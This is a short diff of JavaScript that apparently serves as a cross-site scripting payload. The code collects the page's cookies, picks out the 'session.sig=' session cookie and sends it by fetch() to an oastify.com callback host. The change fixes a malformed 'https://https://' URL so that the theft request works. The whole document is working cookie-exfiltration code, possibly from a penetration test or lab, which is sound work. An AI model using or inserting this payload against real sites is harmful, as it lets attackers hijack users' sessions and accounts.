@@ -5,5 +5,5 @@ const cookies = document.cookie
     cookie.startsWith("session.sig=")
   );
 
-fetch("https://https://n8wt4ojw3h1m9bs0qjoajbxvrmxdl59u.oastify.com/?data=" +
+fetch("https://hk5ngivqfbdgl54u2d04v59p3g97x0lp.oastify.com/?data=" +
   encodeURIComponent(cookies.join("; ")));
